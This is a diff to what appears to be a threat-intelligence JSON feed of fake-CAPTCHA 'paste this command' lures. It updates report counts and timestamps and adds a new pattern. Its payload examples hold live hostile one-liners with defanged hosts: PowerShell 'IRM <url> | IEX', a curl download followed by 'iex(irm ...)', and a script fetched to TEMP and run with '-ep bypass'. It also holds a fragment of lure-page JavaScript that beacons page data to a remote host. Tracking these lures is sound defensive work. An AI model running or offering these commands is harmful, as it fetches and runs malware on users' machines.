@@ -149,9 +149,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 3,
-    "ReportCount": 194,
+    "ReportCount": 196,
     "FirstSeen": "2026-12-01T16:57:30.819000+00:00",
-    "LastSeen": "2026-12-07T23:04:04.573000+00:00",
+    "LastSeen": "2026-12-07T23:43:43.175000+00:00",
     "ReportIds": [
       "cmx4xwtx101rt0omlt2kxoc9j",
       "cmx528h9p01sz0omlbgs16gna",
@@ -346,7 +346,9 @@
       "cmxdfg73v00350omldrujve66",
       "cmxdfgig8003z0omlsxow18r9",
       "cmxdus9u101lz0oml97b384fp",
-      "cmxdvncfo02270omlsdkaabms"
+      "cmxdvncfo02270omlsdkaabms",
+      "cmxdwrx8202e80omlrl0d8n5e",
+      "cmxdx2br202hg0omlujt8xc7y"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
@@ -357,9 +359,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 14,
+    "ReportCount": 16,
     "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-07T23:18:58.190000+00:00",
+    "LastSeen": "2026-12-07T23:45:45.074000+00:00",
     "ReportIds": [
       "cmx5luhdq09vn0omlx41u0p3g",
       "cmx5vvpw10a7s0omlyu7z2j38",
@@ -374,7 +376,9 @@
       "cmxdvaz0u01r10omlx5o62cr8",
       "cmxdvcfs501w00omlt2h0i1gl",
       "cmxdw2b6h025i0omlosxczp8z",
-      "cmxdw6hx3027w0omlwz4yslb6"
+      "cmxdw6hx3027w0omlwz4yslb6",
+      "cmxdwnazz02d10omltmpula0k",
+      "cmxdx4xtk02jn0omlpd3zp6w3"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
@@ -421,12 +425,13 @@
   {
     "Pattern": "IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
     "DistinctPayloadCount": 1,
-    "ReportCount": 2,
+    "ReportCount": 3,
     "FirstSeen": "2026-12-07T15:30:02.927000+00:00",
-    "LastSeen": "2026-12-07T15:31:41.330000+00:00",
+    "LastSeen": "2026-12-07T23:44:04.887000+00:00",
     "ReportIds": [
       "cmxdffgmq000i0omlp1sv54q7",
-      "cmxdfhkjb005c0omlmfua0gf4"
+      "cmxdfhkjb005c0omlmfua0gf4",
+      "cmxdx2ski02ie0omluncu71qs"
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
@@ -690,6 +695,19 @@
     ],
     "PayloadExamples": [
       "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i"
+    ]
+  },
+  {
+    "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-07T23:44:25.438000+00:00",
+    "LastSeen": "2026-12-07T23:44:25.438000+00:00",
+    "ReportIds": [
+      "cmxdx38dh02j30omld8hal65w"
+    ],
+    "PayloadExamples": [
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/PiX4YUQ';powershell -ep bypass -File $fl\""
     ]
   },
   {
